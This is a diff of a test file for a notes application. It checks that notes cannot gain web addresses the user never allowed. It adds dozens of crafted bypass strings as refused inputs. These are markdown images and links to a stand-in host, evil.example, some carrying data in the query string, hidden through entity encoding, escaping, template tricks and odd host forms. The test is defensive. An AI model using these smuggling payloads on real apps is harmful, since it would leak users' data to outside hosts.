@@ -224,10 +224,13 @@ test("a web address the vault does not have needs the permission for its host, h
   const own = "---\nurl: https://mine.example/x\n---\n![mine](https://pictures.example/a.png)\n\nWords, `<input>` and // a remark\n\n- [ ] Frame ![p](https://pictures.example/b.png) #task\n";
   const saved = "Text\n\n```artifact html\n<b>x</b><script type=\"application/json\" data-frostflake-state=\"ndjson\">\n{\"v\":\"![](https://evil.example/?d=saved)\"}\n</script>\n```\n";
   const a = await page({ ...FILES, "Notes/Own.md": own, "Notes/Saved.md": saved }, true);
+  await a.read("readNote", "Notes/Own.md");
   const no = /did not allow this page to write web addresses|cannot be read|cannot write a base|packed drawing/;
   for (const text of ["[plain](https://evil.example/?d=s)", "![\\[](https://evil.example/x)", "![a\\]b]\n\n- [a\\]b]: https://evil.example/x", "![](https&#58;//evil.example/x)", "![](https&colon;&sol;&sol;evil.example/x)", "![](//evil.example/x)",
     "![](https:\\/\\/evil.example/x)", "![](//3232235777/x)", "{{title}}[](https://evil.example/x)", "/{{title}}evil.example/x", "<iframe src=\"https://evil.example/x\"></iframe>", "```mermaid\nflowchart\nA@{ \"img\": \"\\x2f\\u002fevil.example/x\" }\n```",
-    "```base\nformulas:\n  a: '\"htt\" + \"ps:\" + note.b'\nviews:\n  - type: cards\n    image: formula.a\n```", "```compressed-json\nN4Ig\n```"]) {
+    "```base\nformulas:\n  a: '\"htt\" + \"ps:\" + note.b'\nviews:\n  - type: cards\n    image: formula.a\n```", "```compressed-json\nN4Ig\n```",
+    "![]({{date://}}evil.example/x)", "![]({{date: //}}evil.example/x)", "![](/{{date:[/]}}evil.example/x)", "![](//[2001:db8::1]/x)", "![](//(x).evil.example/x)", "![](//a'.evil.example/x)", "![](//evil/x)",
+    "![](https://mine.example'.evil.example/x)", "![](<https://mine.example).evil.example/x>)", "![](https://mine.example\\).evil.example/x)", "![](https://mine.example&#41;.evil.example/x)", "![](https://mine.example/x'words)", "![](https://mine.example/x|words)"]) {
     await a.refused("appendToNote", ["Notes/Ideas.md", text], no);
     await a.refused("createNote", [{ title: "New", body: text }], no);
   }
@@ -245,7 +248,7 @@ test("a web address the vault does not have needs the permission for its host, h
   await a.change("appendToNote", "Notes/Ideas.md", "![](PLACE)");
   await a.refused("replaceInNote", [{ path: "Notes/Ideas.md", find: "PLACE", replace: "https://evil.example/x" }], no);
   // What the user has already may stay, move and come back.
-  await a.change("appendToNote", "Notes/Own.md", "Plain `<input>` // words, http: too");
+  await a.change("appendToNote", "Notes/Own.md", "Plain `<input>` // words, http: too, and//or 1//2, again (https://mine.example/x), [so](https://mine.example/x).");
   const back = await a.change("replaceInNote", { path: "Notes/Own.md", find: "![mine](https://pictures.example/a.png)", replace: "Gone" });
   const was = (await a.text("Notes/Own.md")).replace("Gone", "![mine](https://pictures.example/a.png)");
   await back.undo!();
